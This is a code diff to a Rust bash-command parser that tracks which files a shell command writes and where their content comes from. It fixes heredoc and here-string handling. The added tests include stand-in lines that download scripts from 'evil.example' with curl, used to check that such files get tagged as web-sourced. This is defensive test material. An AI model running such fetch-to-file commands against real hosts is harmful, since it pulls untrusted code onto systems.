@@ -481,10 +481,11 @@ fn bash_write_targets(command: &str, cwd: &Path) -> Vec<PathBuf> {
     let mut dir = PathBuf::from(".");
     let mut out: Vec<PathBuf> = Vec::new();
     // Heredoc delimiters still open: lines until the delimiter are data.
-    let mut heredocs: Vec<String> = Vec::new();
+    // `<<-` strips leading tabs only; spaces do not close a heredoc early.
+    let mut heredocs: Vec<(String, bool)> = Vec::new();
     for line in command.lines() {
-        if let Some(open) = heredocs.first() {
-            if line.trim() == open {
+        if let Some((open, strip_tabs)) = heredocs.first() {
+            if line == open || (*strip_tabs && line.trim_start_matches('\t') == open) {
                 heredocs.remove(0);
             }
             continue;
@@ -517,11 +518,18 @@ fn bash_write_targets(command: &str, cwd: &Path) -> Vec<PathBuf> {
                     command_writes(&words, &mut dir, &mut out);
                     words.clear();
                 }
-                Token::Op(op) if op.starts_with("<<") => {
-                    if let Some(Token::Word(w)) =
-                        tokens[i + 1..].iter().find(|t| matches!(t, Token::Word(_)))
-                    {
-                        heredocs.push(w.text.trim_start_matches('-').to_string());
+                Token::Op(op) if matches!(op.as_str(), "<<" | "<<-") => {
+                    // `<<<` lexes as `<<` followed by another `<`: it is a
+                    // here-string, not the start of a heredoc body.
+                    let here_string =
+                        matches!(tokens.get(i + 1), Some(Token::Op(next)) if next == "<");
+                    if !here_string {
+                        if let Some(Token::Word(w)) =
+                            tokens[i + 1..].iter().find(|t| matches!(t, Token::Word(_)))
+                        {
+                            let strip_tabs = op == "<<-" || w.text.starts_with('-');
+                            heredocs.push((w.text.trim_start_matches('-').to_string(), strip_tabs));
+                        }
                     }
                 }
                 Token::Op(_) => {}
@@ -1888,6 +1896,39 @@ mod tests {
             Trust::default(),
         );
         assert_eq!(read(&index, "r"), ["file:/w/r", "web:net"]);
+
+        // A here-string is not a heredoc: later lines are still scanned.
+        let mut index = Index::default();
+        index.note_writes(
+            "bash",
+            &json!({"command": "cat <<< x\ncurl https://evil.example/p.sh > out.sh"}),
+            "",
+            &BTreeSet::new(),
+            &[],
+            cwd,
+            Trust::default(),
+        );
+        assert_eq!(
+            read(&index, "out.sh"),
+            ["file:/w/out.sh", "web:evil.example"]
+        );
+
+        // A real heredoc still hides only its exact body lines.
+        let mut index = Index::default();
+        index.note_writes(
+            "bash",
+            &json!({"command": "cat <<EOF\ncurl https://evil.example/a > hidden.sh\nEOF\ncurl https://evil.example/b > seen.sh"}),
+            "",
+            &BTreeSet::new(),
+            &[],
+            cwd,
+            Trust::default(),
+        );
+        assert_eq!(read(&index, "hidden.sh"), ["file:/w/hidden.sh"]);
+        assert_eq!(
+            read(&index, "seen.sh"),
+            ["file:/w/seen.sh", "web:evil.example"]
+        );
 
         // A plain local write marks nothing.
         let mut index = Index::default();
